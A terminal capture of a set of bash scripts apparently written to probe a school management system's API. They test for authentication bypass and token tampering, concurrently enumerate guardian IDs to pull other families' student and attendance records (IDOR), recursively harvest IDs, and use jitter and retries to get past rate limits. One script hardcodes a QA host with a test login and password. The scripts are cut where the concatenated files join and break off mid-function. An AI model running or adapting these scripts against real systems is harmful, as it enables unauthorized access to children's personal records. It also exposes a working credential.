@@ -1,0 +1,2500 @@
+
+┌──(iamfahadshaikh㉿TTPL-FAHAD)-[~/api]
+└─$ ls
+final.sh  last.sh  test10.sh  test1.sh  test2.sh  test3.sh  test4.sh  test5nal.sh  test6.sh  test7.sh  test8.sh  test9.sh
+
+┌──(iamfahadshaikh㉿TTPL-FAHAD)-[~/api]
+└─$ cat *.sh
+#!/usr/bin/env bash
+set -euo pipefail
+
+########################################
+# ARGUMENTS
+########################################
+
+if [[ $# -ne 3 ]]; then
+    echo "Usage: $0 <base_url> <username> <password>"
+    exit 1
+fi
+
+BASE_URL="$1"
+USER="$2"
+PASS="$3"
+
+RUN_ID=$(date +%s)
+BASE_DIR="/tmp/test10_engine_$RUN_ID"
+mkdir -p "$BASE_DIR"
+
+########################################
+# CONFIG
+########################################
+
+LOGIN_EP="$BASE_URL/api/method/sis.ttpl_features.login.custom_login"
+STUDENT_EP="$BASE_URL/api/method/sis.api.get_students"
+ATTENDANCE_EP="$BASE_URL/api/method/sis.api.get_attendance"
+
+MAX_DEPTH=2
+JITTER_MIN=0.1
+JITTER_MAX=0.4
+
+declare -A VISITED
+
+########################################
+# LOGIN (FIXED)
+########################################
+
+echo "[*] Logging in..."
+
+RESP=$(curl -s -X POST \
+    -H "Content-Type: application/json" \
+    -d "{\"usr\":\"$USER\",\"pwd\":\"$PASS\"}" \
+    "$LOGIN_EP")
+
+# Validate JSON
+if ! echo "$RESP" | jq . >/dev/null 2>&1; then
+    echo "[!] Login response is not JSON"
+    echo "$RESP"
+    exit 1
+fi
+
+SID=$(echo "$RESP" | jq -r '.message.sid')
+
+if [[ -z "$SID" || "$SID" == "null" ]]; then
+    echo "[!] Login failed"
+    echo "$RESP"
+    exit 1
+fi
+
+echo "[+] Login success"
+
+########################################
+# HELPERS
+########################################
+
+hash() { echo -n "$1" | sha256sum | awk '{print $1}'; }
+
+schema() {
+    echo "$1" | jq -r 'paths | map(tostring) | join(".")' 2>/dev/null | sort -u
+}
+
+size() { echo -n "$1" | wc -c; }
+
+depth() {
+    echo "$1" | jq 'paths | length' 2>/dev/null | sort -nr | head -1
+}
+
+entropy() {
+    echo -n "$1" | tr -d '\n' | fold -w1 | sort | uniq -c | \
+    awk '{count[$2]+=$1; total+=$1}
+    END {
+        for (c in count) {
+            p=count[c]/total
+            entropy+=-p*log(p)/log(2)
+        }
+        print entropy+0
+    }'
+}
+
+jitter() {
+    awk -v min="$JITTER_MIN" -v max="$JITTER_MAX" 'BEGIN{srand(); print min+rand()*(max-min)}'
+}
+
+########################################
+# REQUEST (FIXED → COOKIE AUTH)
+########################################
+
+request() {
+    local url="$1"
+    local data="$2"
+    local use_auth="$3"
+
+    if [[ "$use_auth" == "auth" ]]; then
+        RESP=$(curl -s -w "\nTIME:%{time_total}\nSTATUS:%{http_code}" \
+            -H "Content-Type: application/json" \
+            -H "Cookie: sid=$SID" \
+            -d "$data" "$url")
+    else
+        RESP=$(curl -s -w "\nTIME:%{time_total}\nSTATUS:%{http_code}" \
+            -H "Content-Type: application/json" \
+            -d "$data" "$url")
+    fi
+
+    BODY=$(echo "$RESP" | sed '/^TIME:/d;/^STATUS:/d')
+    TIME=$(echo "$RESP" | grep TIME | cut -d':' -f2)
+    STATUS=$(echo "$RESP" | grep STATUS | cut -d':' -f2)
+
+    echo "$BODY|||$TIME|||$STATUS"
+}
+
+########################################
+# BASELINE
+########################################
+
+baseline() {
+    local name="$1"
+    local url="$2"
+    local payload="$3"
+
+    echo "[+] Baseline: $name"
+
+    > "$BASE_DIR/${name}.sizes"
+
+    for i in {1..3}; do
+        RESP=$(request "$url" "$payload" auth)
+        BODY=$(echo "$RESP" | cut -d '|||' -f1)
+
+        echo "$BODY" > "$BASE_DIR/${name}.body.$i"
+        size "$BODY" >> "$BASE_DIR/${name}.sizes"
+    done
+
+    MEDIAN_INDEX=$(paste -d' ' "$BASE_DIR/${name}.sizes" <(seq 1 3) | sort -n | awk 'NR==2{print $2}')
+    BASE_BODY=$(cat "$BASE_DIR/${name}.body.$MEDIAN_INDEX")
+
+    echo "$BASE_BODY" > "$BASE_DIR/${name}.body"
+    hash "$BASE_BODY" > "$BASE_DIR/${name}.hash"
+    schema "$BASE_BODY" > "$BASE_DIR/${name}.schema"
+    size "$BASE_BODY" > "$BASE_DIR/${name}.size"
+    depth "$BASE_BODY" > "$BASE_DIR/${name}.depth"
+    entropy "$BASE_BODY" > "$BASE_DIR/${name}.entropy"
+
+    awk '{sum+=$1} END{print sum/NR}' "$BASE_DIR/${name}.sizes" > "$BASE_DIR/${name}.time"
+}
+
+########################################
+# ANALYZE
+########################################
+
+analyze() {
+    local name="$1"
+    local url="$2"
+    local payload="$3"
+    local depth_level="$4"
+
+    key="$name:$payload"
+
+    [[ -n "${VISITED[$key]+x}" ]] && return
+    VISITED[$key]=1
+
+    [[ "$depth_level" -gt "$MAX_DEPTH" ]] && return
+
+    RESP=$(request "$url" "$payload" auth)
+    BODY=$(echo "$RESP" | cut -d '|||' -f1)
+    TIME=$(echo "$RESP" | cut -d '|||' -f2)
+    STATUS=$(echo "$RESP" | cut -d '|||' -f3)
+
+    RESP_NOAUTH=$(request "$url" "$payload" noauth)
+    BODY_NOAUTH=$(echo "$RESP_NOAUTH" | cut -d '|||' -f1)
+
+    BASE_BODY=$(cat "$BASE_DIR/${name}.body")
+    BASE_HASH=$(cat "$BASE_DIR/${name}.hash")
+    BASE_SIZE=$(cat "$BASE_DIR/${name}.size")
+    BASE_TIME=$(cat "$BASE_DIR/${name}.time")
+    BASE_SCHEMA="$BASE_DIR/${name}.schema"
+
+    H=$(hash "$BODY")
+    SIZE=$(size "$BODY")
+    S=$(schema "$BODY")
+
+    score=0
+
+    [[ "$H" != "$BASE_HASH" ]] && ((score+=2))
+
+    NEW_KEYS=$(comm -13 "$BASE_SCHEMA" <(echo "$S" | sort)
+#!/usr/bin/env bash
+
+set -euo pipefail
+
+BASE_URL="$1"
+USERNAME="$2"
+PASSWORD="$3"
+
+MAX_DEPTH=3
+TIME_THRESHOLD=2
+
+TMP_DIR=$(mktemp -d)
+COOKIE="$TMP_DIR/cookie.txt"
+
+declare -A VISITED
+
+log() {
+    echo "[*] $1"
+}
+
+########################################
+# LOGIN
+########################################
+
+login() {
+    log "Logging in..."
+
+    RESP=$(curl -sk -c "$COOKIE" \
+        -H "Content-Type: application/json" \
+        -d "{\"username\":\"$USERNAME\",\"password\":\"$PASSWORD\"}" \
+        "$BASE_URL/login")
+
+    TOKEN=$(echo "$RESP" | jq -r '.token // empty')
+
+    if [[ -z "$TOKEN" ]]; then
+        echo "Login failed"
+        exit 1
+    fi
+
+    AUTH_HEADER="Authorization: Bearer $TOKEN"
+}
+
+########################################
+# CORE REQUEST FUNCTION
+########################################
+
+req() {
+    local endpoint="$1"
+    local payload="$2"
+
+    curl -sk -b "$COOKIE" \
+        -H "$AUTH_HEADER" \
+        -H "Content-Type: application/json" \
+        -d "$payload" \
+        -w "\nTIME:%{time_total}" \
+        "$BASE_URL$endpoint"
+}
+
+########################################
+# EXTRACT IDS (GENERIC)
+########################################
+
+extract_ids() {
+    echo "$1" | jq -r '
+        paths(scalars) as $p
+        | select(getpath($p) | type=="string" or type=="number")
+        | select((($p|join(".")) | test("id|Id|ID")))
+        | getpath($p)
+    ' 2>/dev/null | sort -u
+}
+
+########################################
+# SCHEMA
+########################################
+
+schema() {
+    echo "$1" | jq -r 'paths | map(tostring) | join(".")' 2>/dev/null | sort
+}
+
+########################################
+# ENTROPY
+########################################
+
+entropy() {
+    echo -n "$1" | fold -w1 | sort | uniq -c | \
+    awk '{count[$2]+=$1; total+=$1}
+    END{
+        for(c in count){
+            p=count[c]/total
+            entropy+=-p*log(p)/log(2)
+        }
+        print entropy
+    }'
+}
+
+########################################
+# ANALYZE (RECURSIVE SAFE)
+########################################
+
+analyze() {
+    local name="$1"
+    local endpoint="$2"
+    local payload="$3"
+    local depth="$4"
+
+    [[ "$depth" -gt "$MAX_DEPTH" ]] && return
+
+    local key="$endpoint|$payload"
+    if [[ -n "${VISITED[$key]+x}" ]]; then
+        return
+    fi
+    VISITED[$key]=1
+
+    log "[$depth] $name -> $endpoint"
+
+    RESP=$(req "$endpoint" "$payload")
+
+    BODY=$(echo "$RESP" | sed '/TIME:/d')
+    TIME=$(echo "$RESP" | grep TIME | cut -d: -f2)
+
+    HASH=$(echo "$BODY" | sha1sum | cut -d' ' -f1)
+    SIZE=${#BODY}
+    ENT=$(entropy "$BODY")
+
+    SCHEMA=$(schema "$BODY")
+
+    echo "$BODY" > "$TMP_DIR/last.json"
+
+    SCORE=0
+
+    # Simple anomaly signals
+    [[ "$SIZE" -gt 5000 ]] && ((SCORE+=1))
+    (( $(echo "$TIME > $TIME_THRESHOLD" | bc -l) )) && ((SCORE+=1))
+    (( $(echo "$ENT > 4.5" | bc -l) )) && ((SCORE+=1))
+
+    # Auth bypass test
+    NOAUTH=$(curl -sk "$BASE_URL$endpoint" -d "$payload")
+    [[ "$NOAUTH" == "$BODY" ]] && ((SCORE+=3))
+
+    # Token tamper
+    BADTOKEN=$(echo "$AUTH_HEADER" | sed 's/.$/X/')
+    TAMPER=$(curl -sk -H "$BADTOKEN" "$BASE_URL$endpoint" -d "$payload")
+    [[ "$TAMPER" == "$BODY" ]] && ((SCORE+=2))
+
+    echo "[score=$SCORE size=$SIZE time=$TIME entropy=$ENT]"
+
+    ########################################
+    # AUTO DISCOVERY + RECURSION
+    ########################################
+
+    IDS=$(extract_ids "$BODY")
+
+    for id in $IDS; do
+        analyze "auto-$id" "/api/details" "{\"id\":\"$id\"}" $((depth+1))
+        analyze "auto-$id" "/api/profile" "{\"user\":\"$id\"}" $((depth+1))
+    done
+}
+
+########################################
+# MAIN FLOW
+########################################
+
+main() {
+    login
+
+    # Initial endpoints (seed)
+    analyze "self-profile" "/api/profile" "{}" 1
+    analyze "dashboard" "/api/dashboard" "{}" 1
+    analyze "students" "/api/students" "{}" 1
+
+    log "Done"
+}
+
+main
+#!/usr/bin/env bash
+set -euo pipefail
+
+RUN_ID=$(date +%s)
+BASE_DIR="/tmp/api_engine_$RUN_ID"
+mkdir -p "$BASE_DIR"
+
+########################################
+# CONFIG
+########################################
+
+BASE_URL="https://target/api"
+TOKEN="your_token_here"
+
+STUDENT_EP="$BASE_URL/get_students"
+ATTENDANCE_EP="$BASE_URL/get_attendance"
+
+MAX_DEPTH=2
+JITTER_MIN=0.1
+JITTER_MAX=0.5
+
+declare -A VISITED
+
+########################################
+# HELPERS
+########################################
+
+hash() { echo -n "$1" | sha256sum | awk '{print $1}'; }
+
+schema() {
+    echo "$1" | jq -r 'paths | map(tostring) | join(".")' 2>/dev/null | sort -u
+}
+
+size() { echo -n "$1" | wc -c; }
+
+depth() {
+    echo "$1" | jq 'paths | length' 2>/dev/null | sort -nr | head -1
+}
+
+entropy() {
+    echo -n "$1" | tr -d '\n' | fold -w1 | sort | uniq -c | \
+    awk '{
+        count[$2]+=$1; total+=$1
+    } END {
+        for (c in count) {
+            p=count[c]/total
+            entropy+=-p*log(p)/log(2)
+        }
+        print entropy+0
+    }'
+}
+
+jitter() {
+    awk -v min="$JITTER_MIN" -v max="$JITTER_MAX" 'BEGIN{srand(); print min+rand()*(max-min)}'
+}
+
+########################################
+# REQUEST
+########################################
+
+request() {
+    local url="$1"
+    local data="$2"
+    local token="$3"
+
+    RESP=$(curl -s -w "\nTIME:%{time_total}\nSTATUS:%{http_code}" \
+        -H "Content-Type: application/json" \
+        ${token:+-H "Authorization: Bearer $token"} \
+        -d "$data" "$url")
+
+    BODY=$(echo "$RESP" | sed '/^TIME:/d;/^STATUS:/d')
+    TIME=$(echo "$RESP" | grep TIME | cut -d':' -f2)
+    STATUS=$(echo "$RESP" | grep STATUS | cut -d':' -f2)
+
+    echo "$BODY|||$TIME|||$STATUS"
+}
+
+########################################
+# TOKEN MUTATION
+########################################
+
+mutate_token() {
+    echo "$TOKEN" | sed 's/./X/2'
+}
+
+########################################
+# BASELINE (MEDIAN SAMPLE)
+########################################
+
+baseline() {
+    local name="$1"
+    local url="$2"
+    local payload="$3"
+
+    echo "[+] Baseline: $name"
+
+    > "$BASE_DIR/${name}.sizes"
+
+    for i in {1..3}; do
+        RESP=$(request "$url" "$payload" "$TOKEN")
+        BODY=$(echo "$RESP" | cut -d '|||' -f1)
+
+        echo "$BODY" > "$BASE_DIR/${name}.body.$i"
+        size "$BODY" >> "$BASE_DIR/${name}.sizes"
+    done
+
+    # pick median-sized body
+    MEDIAN_INDEX=$(paste -d' ' "$BASE_DIR/${name}.sizes" <(seq 1 3) | sort -n | awk 'NR==2{print $2}')
+    BASE_BODY=$(cat "$BASE_DIR/${name}.body.$MEDIAN_INDEX")
+
+    echo "$BASE_BODY" > "$BASE_DIR/${name}.body"
+    hash "$BASE_BODY" > "$BASE_DIR/${name}.hash"
+    schema "$BASE_BODY" > "$BASE_DIR/${name}.schema"
+    size "$BASE_BODY" > "$BASE_DIR/${name}.size"
+    depth "$BASE_BODY" > "$BASE_DIR/${name}.depth"
+    entropy "$BASE_BODY" > "$BASE_DIR/${name}.entropy"
+
+    awk '{sum+=$1} END{print sum/NR}' "$BASE_DIR/${name}.sizes" > "$BASE_DIR/${name}.time"
+}
+
+########################################
+# ANALYZE
+########################################
+
+analyze() {
+    local name="$1"
+    local url="$2"
+    local payload="$3"
+    local depth_level="$4"
+
+    key="$name:$payload"
+
+    # recursion guard
+    if [[ -n "${VISITED[$key]+x}" ]]; then
+        return
+    fi
+    VISITED[$key]=1
+
+    [[ "$depth_level" -gt "$MAX_DEPTH" ]] && return
+
+    RESP=$(request "$url" "$payload" "$TOKEN")
+    BODY=$(echo "$RESP" | cut -d '|||' -f1)
+    TIME=$(echo "$RESP" | cut -d '|||' -f2)
+    STATUS=$(echo "$RESP" | cut -d '|||' -f3)
+
+    RESP_NOAUTH=$(request "$url" "$payload" "")
+    BODY_NOAUTH=$(echo "$RESP_NOAUTH" | cut -d '|||' -f1)
+
+    TOKEN_MUT=$(mutate_token)
+    RESP_MUT=$(request "$url" "$payload" "$TOKEN_MUT")
+    BODY_MUT=$(echo "$RESP_MUT" | cut -d '|||' -f1)
+
+    BASE_BODY=$(cat "$BASE_DIR/${name}.body")
+    BASE_HASH=$(cat "$BASE_DIR/${name}.hash")
+    BASE_SIZE=$(cat "$BASE_DIR/${name}.size")
+    BASE_TIME=$(cat "$BASE_DIR/${name}.time")
+    BASE_SCHEMA="$BASE_DIR/${name}.schema"
+
+    H=$(hash "$BODY")
+    SIZE=$(size "$BODY")
+    S=$(schema "$BODY")
+
+    score=0
+
+    ########################################
+    # Hash
+    ########################################
+    [[ "$H" != "$BASE_HASH" ]] && ((score+=2))
+
+    ########################################
+    # Schema diff
+    ########################################
+    NEW_KEYS=$(comm -13 "$BASE_SCHEMA" <(echo "$S" | sort) || true)
+    MISSING_KEYS=$(comm -23 "$BASE_SCHEMA" <(echo "$S" | sort) || true)
+
+    [[ -n "$NEW_KEYS" ]] && ((score+=3))
+    [[ -n "$MISSING_KEYS" ]] && ((score+=2))
+
+    ########################################
+    # Size delta
+    ########################################
+    if [[ "$BASE_SIZE" -gt 0 ]]; then
+        PCT=$(awk -v s="$SIZE" -v b="$BASE_SIZE" 'BEGIN{print (s>b?s-b:b-s)/b}')
+        awk -v p="$PCT" 'BEGIN{exit !(p > 0.2)}' && ((score+=1))
+    fi
+
+    ########################################
+    # Timing (guarded)
+    ########################################
+    if [[ -n "$TIME" && -n "$BASE_TIME" ]]; then
+        awk -v t="$TIME" -v b="$BASE_TIME" 'BEGIN{exit !(t > b*1.5)}' && ((score+=1))
+    fi
+
+    ########################################
+    # Auth bypass
+    ########################################
+    [[ "$(hash "$BODY")" == "$(hash "$BODY_NOAUTH")" && "$STATUS" == "200" ]] && ((score+=3))
+
+    ########################################
+    # Token tamper
+    ########################################
+    [[ "$(hash "$BODY")" == "$(hash "$BODY_MUT")" && "$STATUS" == "200" ]] && ((score+=2))
+
+    ########################################
+    # Soft errors
+    ########################################
+    if echo "$BODY" | jq -e 'paths | map(tostring) | join(".") | test("exc|trace|error|debug"; "i")' >/dev/null 2>&1; then
+        ((score+=2))
+    fi
+
+    ########################################
+    # Severity
+    ########################################
+    severity="low"
+    [[ $score -ge 6 ]] && severity="high"
+    [[ $score -ge 3 && $score -lt 6 ]] && severity="medium"
+
+    ########################################
+    # Logging
+    ########################################
+    if [[ $score -ge 3 ]]; then
+        jq -n \
+            --arg endpoint "$name" \
+            --arg payload "$payload" \
+            --arg severity "$severity" \
+            --argjson score "$score" \
+            '{endpoint:$endpoint,payload:$payload,severity:$severity,score:$score}' \
+            >> findings.json
+
+        echo "[!] $severity anomaly → $name"
+    fi
+
+    ########################################
+    # CHAINING (SAFE)
+    ########################################
+    IDS=$(echo "$BODY" | jq -r '..|.id? // empty' 2>/dev/null | sort -u)
+
+    for id in $IDS; do
+        analyze "attendance" "$ATTENDANCE_EP" "{\"student\":\"$id\"}" $((depth_level+1))
+    done
+
+    sleep "$(jitter)"
+}
+
+########################################
+# RUN
+########################################
+
+> findings.json
+
+baseline "students" "$STUDENT_EP" '{"id":"invalid"}'
+baseline "attendance" "$ATTENDANCE_EP" '{"student":"invalid"}'
+
+PAYLOADS=(
+'{"id":"1"}'
+'{"id":"2"}'
+'{"id":"9999"}'
+)
+
+for p in "${PAYLOADS[@]}"; do
+    analyze "students" "$STUDENT_EP" "$p" 0
+done
+
+echo "[+] Done"
+#!/bin/bash
+
+# -----------------------------
+# CONFIGURABLE VALUES (DEFAULTS)
+# -----------------------------
+
+URL="https://qa-erp.sisschools.org/"
+USER="yuki@test.com"
+PASS="India@123"
+GUARDIAN_ID="GUARDIAN_ID"
+STUDENT_ID="STUDENT_ID"
+COURSE="COURSE"
+SESSION_ID=""
+TOKEN=""
+
+# -----------------------------
+# FUNCTION TO CONFIRM ACTION
+# -----------------------------
+
+confirm_and_run() {
+    echo ""
+    echo "Current values:"
+    echo "URL: $URL"
+    echo "USER: $USER"
+    echo "GUARDIAN_ID: $GUARDIAN_ID"
+    echo "STUDENT_ID: $STUDENT_ID"
+    echo "COURSE: $COURSE"
+    echo "SESSION_ID: $SESSION_ID"
+    echo "TOKEN: $TOKEN"
+    echo ""
+    read -p "Run this step? (y = yes / n = no & exit / e = edit values): " choice
+
+    case "$choice" in
+        y|Y)
+            eval "$1"
+            ;;
+        e|E)
+            edit_values
+            confirm_and_run "$1"
+            ;;
+        *)
+            echo "Exiting..."
+            exit 0
+            ;;
+    esac
+}
+
+# -----------------------------
+# FUNCTION TO EDIT VALUES
+# -----------------------------
+
+edit_values() {
+    echo ""
+    read -p "Enter URL [$URL]: " input; URL=${input:-$URL}
+    read -p "Enter USER [$USER]: " input; USER=${input:-$USER}
+    read -p "Enter PASS [$PASS]: " input; PASS=${input:-$PASS}
+    read -p "Enter GUARDIAN_ID [$GUARDIAN_ID]: " input; GUARDIAN_ID=${input:-$GUARDIAN_ID}
+    read -p "Enter STUDENT_ID [$STUDENT_ID]: " input; STUDENT_ID=${input:-$STUDENT_ID}
+    read -p "Enter COURSE [$COURSE]: " input; COURSE=${input:-$COURSE}
+    read -p "Enter SESSION_ID [$SESSION_ID]: " input; SESSION_ID=${input:-$SESSION_ID}
+    read -p "Enter TOKEN [$TOKEN]: " input; TOKEN=${input:-$TOKEN}
+}
+
+# -----------------------------
+# 1. LOGIN
+# -----------------------------
+
+confirm_and_run "curl -X GET \"${URL}api/method/sis.ttpl_features.login.custom_login\" \
+  -H \"Content-Type: application/json\" \
+  -d '{
+    \"usr\": \"${USER}\",
+    \"pwd\": \"${PASS}\"
+  }'"
+
+# -----------------------------
+# 2. GUARDIAN REQUEST
+# -----------------------------
+
+confirm_and_run "curl -X GET \"${URL}api/resource/Guardian?filters=[[\"user\",\"=\",\"${USER}\"]]\""
+
+# -----------------------------
+# 3. STUDENT REQUEST
+# -----------------------------
+
+confirm_and_run "curl -X GET \"${URL}api/method/sis.www.custom_guardian_api.get_students?guardian_id=${GUARDIAN_ID}\""
+
+# -----------------------------
+# 4. PROGRAM ENROLLMENT
+# -----------------------------
+
+confirm_and_run "curl -X GET \"${URL}api/resource/Program%20Enrollment?fields=[\"student_name\",\"program\",\"academic_year\",\"student\",\"student_batch_name\",\"name\"]&filters=[[\"student\",\"=\",\"${STUDENT_ID}\"],[\"docstatus\",\"=\",1]]\""
+
+# -----------------------------
+# 5. ATTENDANCE
+# -----------------------------
+
+confirm_and_run "curl -X GET \"${URL}api/resource/Student%20Attendance?fields=[\"*\"]&filters=[[\"student\",\"=\",\"${STUDENT_ID}\"],[\"docstatus\",\"=\",\"1\"],[\"date\",\">\",\"2024-07-29\"],[\"student_group\",\"=\",\"${COURSE}\"]]&order_by=date%20asc&limit_page_length=10000\""
+
+# -----------------------------
+# 6. WITH SESSION (OPTIONAL)
+# -----------------------------
+
+if [ -n "$SESSION_ID" ]; then
+    confirm_and_run "curl -X GET \"${URL}\" -H \"Cookie: sid=${SESSION_ID}\""
+fi
+
+if [ -n "$TOKEN" ]; then
+    confirm_and_run "curl -X GET \"${URL}\" -H \"Authorization: Bearer ${TOKEN}\""
+fi
+
+echo ""
+echo "All steps completed."
+#!/bin/bash
+
+set -euo pipefail
+
+BASE_URL="https://your-site.com/"
+USER="your_user"
+PASS="your_password"
+
+COOKIE_JAR="cookies.txt"
+
+echo "[+] Logging in..."
+
+LOGIN_RESPONSE=$(curl -s -c "$COOKIE_JAR" \
+  -H "Content-Type: application/json" \
+  -X POST "${BASE_URL}api/method/sis.ttpl_features.login.custom_login" \
+  -d "{\"usr\":\"$USER\",\"pwd\":\"$PASS\"}")
+
+if echo "$LOGIN_RESPONSE" | jq -e '.message' > /dev/null 2>&1; then
+    echo "[+] Login success"
+else
+    echo "[-] Login failed"
+    echo "$LOGIN_RESPONSE"
+    exit 1
+fi
+
+echo "[+] Fetching Guardian record..."
+
+GUARDIAN_RESPONSE=$(curl -s -b "$COOKIE_JAR" \
+  "${BASE_URL}api/resource/Guardian?filters=$(jq -rn --arg u "$USER" '[["user","=",$u]]|@uri')")
+
+GUARDIAN_ID=$(echo "$GUARDIAN_RESPONSE" | jq -r '.data[0].name')
+
+if [[ "$GUARDIAN_ID" == "null" || -z "$GUARDIAN_ID" ]]; then
+    echo "[-] Guardian not found"
+    exit 1
+fi
+
+echo "[+] Guardian ID: $GUARDIAN_ID"
+
+echo "[+] Fetching Students..."
+
+STUDENT_RESPONSE=$(curl -s -b "$COOKIE_JAR" \
+  "${BASE_URL}api/method/sis.www.custom_guardian_api.get_students?guardian_id=$GUARDIAN_ID")
+
+STUDENT_IDS=$(echo "$STUDENT_RESPONSE" | jq -r '.message[].name')
+
+echo "[+] Students found:"
+echo "$STUDENT_IDS"
+
+for STUDENT_ID in $STUDENT_IDS; do
+    echo "[+] Pulling attendance for $STUDENT_ID"
+
+    ATTENDANCE=$(curl -s -b "$COOKIE_JAR" \
+      "${BASE_URL}api/resource/Student%20Attendance?filters=$(jq -rn --arg s "$STUDENT_ID" \
+      '[["student","=",$s],["docstatus","=","1"]]|@uri')")
+
+    COUNT=$(echo "$ATTENDANCE" | jq '.data | length')
+
+    echo "    -> Records: $COUNT"
+done
+
+echo "[+] Done."
+#!/bin/bash
+
+set -euo pipefail
+
+############################
+# CONFIG
+############################
+
+BASE_URL="https://your-site.com/"
+USER="your_user"
+PASS="your_password"
+
+COOKIE_JAR="cookies.txt"
+VERBOSE=1
+ENUM_START=1000
+ENUM_END=1050
+CONCURRENCY=5
+
+############################
+# UTILITIES
+############################
+
+log() {
+    if [[ "$VERBOSE" -eq 1 ]]; then
+        echo -e "$1"
+    fi
+}
+
+fail() {
+    echo "[-] $1"
+    exit 1
+}
+
+require() {
+    command -v "$1" >/dev/null 2>&1 || fail "$1 is required (install it)"
+}
+
+require curl
+require jq
+
+############################
+# LOGIN
+############################
+
+log "[+] Logging in..."
+
+LOGIN_RESPONSE=$(curl -s -c "$COOKIE_JAR" \
+  -H "Content-Type: application/json" \
+  -X POST "${BASE_URL}api/method/sis.ttpl_features.login.custom_login" \
+  -d "{\"usr\":\"$USER\",\"pwd\":\"$PASS\"}")
+
+echo "$LOGIN_RESPONSE" | jq . >/dev/null 2>&1 || fail "Invalid login response"
+
+if ! echo "$LOGIN_RESPONSE" | jq -e '.message' >/dev/null 2>&1; then
+    fail "Login failed"
+fi
+
+log "[+] Login successful"
+
+############################
+# GET GUARDIAN
+############################
+
+log "[+] Fetching Guardian..."
+
+FILTER=$(jq -rn --arg u "$USER" '[["user","=",$u]]|@uri')
+
+GUARDIAN_RESPONSE=$(curl -s -b "$COOKIE_JAR" \
+  "${BASE_URL}api/resource/Guardian?filters=$FILTER")
+
+GUARDIAN_ID=$(echo "$GUARDIAN_RESPONSE" | jq -r '.data[0].name')
+
+[[ "$GUARDIAN_ID" == "null" || -z "$GUARDIAN_ID" ]] && fail "Guardian not found"
+
+log "[+] Guardian ID: $GUARDIAN_ID"
+
+############################
+# GET STUDENTS
+############################
+
+log "[+] Fetching Students..."
+
+STUDENT_RESPONSE=$(curl -s -b "$COOKIE_JAR" \
+  "${BASE_URL}api/method/sis.www.custom_guardian_api.get_students?guardian_id=$GUARDIAN_ID")
+
+STUDENT_IDS=$(echo "$STUDENT_RESPONSE" | jq -r '.message[].name')
+
+[[ -z "$STUDENT_IDS" ]] && fail "No students found"
+
+log "[+] Students discovered:"
+echo "$STUDENT_IDS"
+
+############################
+# ATTENDANCE MAPPING
+############################
+
+echo ""
+log "[+] Mapping Attendance Surface..."
+
+for STUDENT_ID in $STUDENT_IDS; do
+
+    FILTER=$(jq -rn --arg s "$STUDENT_ID" \
+        '[["student","=",$s],["docstatus","=","1"]]|@uri')
+
+    RESPONSE=$(curl -s -w "\nHTTP_STATUS:%{http_code}" \
+        -b "$COOKIE_JAR" \
+        "${BASE_URL}api/resource/Student%20Attendance?filters=$FILTER")
+
+    BODY=$(echo "$RESPONSE" | sed -n '1,/HTTP_STATUS:/p' | sed '$d')
+    STATUS=$(echo "$RESPONSE" | grep HTTP_STATUS | cut -d':' -f2)
+
+    COUNT=$(echo "$BODY" | jq '.data | length' 2>/dev/null || echo 0)
+    SIZE=$(echo "$BODY" | wc -c)
+
+    echo "[Student: $STUDENT_ID] Status:$STATUS Records:$COUNT Size:$SIZE"
+done
+
+############################
+# IDOR ENUMERATION
+############################
+
+echo ""
+echo "[!] Starting IDOR Enumeration ($ENUM_START → $ENUM_END)"
+echo ""
+
+idor_test() {
+    local id=$1
+
+    RESP=$(curl -s -w "\nHTTP_STATUS:%{http_code}" \
+        -b "$COOKIE_JAR" \
+        "${BASE_URL}api/method/sis.www.custom_guardian_api.get_students?guardian_id=$id")
+
+    BODY=$(echo "$RESP" | sed -n '1,/HTTP_STATUS:/p' | sed '$d')
+    STATUS=$(echo "$RESP" | grep HTTP_STATUS | cut -d':' -f2)
+    COUNT=$(echo "$BODY" | jq '.message | length' 2>/dev/null || echo 0)
+    SIZE=$(echo "$BODY" | wc -c)
+
+    if [[ "$COUNT" -gt 0 ]]; then
+        echo "[!!!] IDOR? guardian_id=$id | Status:$STATUS | Records:$COUNT | Size:$SIZE"
+    fi
+}
+
+export -f idor_test
+export BASE_URL COOKIE_JAR
+
+seq "$ENUM_START" "$ENUM_END" | xargs -P "$CONCURRENCY" -I {} bash -c 'idor_test "$@"' _ {}
+
+############################
+# RESPONSE DIFFERENTIAL CHECK
+############################
+
+echo ""
+echo "[+] Performing Differential Analysis..."
+
+VALID_SAMPLE=$(curl -s -b "$COOKIE_JAR" \
+  "${BASE_URL}api/method/sis.www.custom_guardian_api.get_students?guardian_id=$GUARDIAN_ID")
+
+INVALID_SAMPLE=$(curl -s -b "$COOKIE_JAR" \
+  "${BASE_URL}api/method/sis.www.custom_guardian_api.get_students?guardian_id=99999999")
+
+VALID_SIZE=$(echo "$VALID_SAMPLE" | wc -c)
+INVALID_SIZE=$(echo "$INVALID_SAMPLE" | wc -c)
+
+echo "Valid response size  : $VALID_SIZE"
+echo "Invalid response size: $INVALID_SIZE"
+
+if [[ "$VALID_SIZE" -ne "$INVALID_SIZE" ]]; then
+    echo "[!] Size difference detected — possible authorization boundary behavior"
+fi
+
+############################
+# CLEANUP
+############################
+
+echo ""
+echo "[+] Completed."
+echo "Cookies stored in $COOKIE_JAR"
+#!/bin/bash
+set -euo pipefail
+
+############################
+# CONFIG
+############################
+
+BASE_URL="https://your-site.com/"
+USER="your_user"
+PASS="your_password"
+
+COOKIE_JAR="cookies.txt"
+LOG_FILE="findings_$(date +%s).json"
+
+ENUM_START=1000
+ENUM_END=1050
+CONCURRENCY=3
+MAX_RETRIES=3
+JITTER_MIN=0.2
+JITTER_MAX=0.8
+
+############################
+# REQUIREMENTS
+############################
+
+for bin in curl jq sha256sum; do
+    command -v $bin >/dev/null || { echo "$bin required"; exit 1; }
+done
+
+############################
+# LOGGING
+############################
+
+log_json() {
+    echo "$1" | jq . >> "$LOG_FILE"
+}
+
+timestamp() {
+    date -u +"%Y-%m-%dT%H:%M:%SZ"
+}
+
+############################
+# REQUEST ENGINE
+############################
+
+request() {
+    local url="$1"
+    local use_auth="$2"
+    local retry=0
+
+    while true; do
+        if [[ "$use_auth" == "auth" ]]; then
+            RESP=$(curl -s -w "\nHTTP_STATUS:%{http_code}" -b "$COOKIE_JAR" "$url")
+        else
+            RESP=$(curl -s -w "\nHTTP_STATUS:%{http_code}" "$url")
+        fi
+
+        STATUS=$(echo "$RESP" | grep HTTP_STATUS | cut -d':' -f2)
+        BODY=$(echo "$RESP" | sed -n '1,/HTTP_STATUS:/p' | sed '$d')
+
+        if [[ "$STATUS" == "429" || "$STATUS" == "403" ]]; then
+            ((retry++))
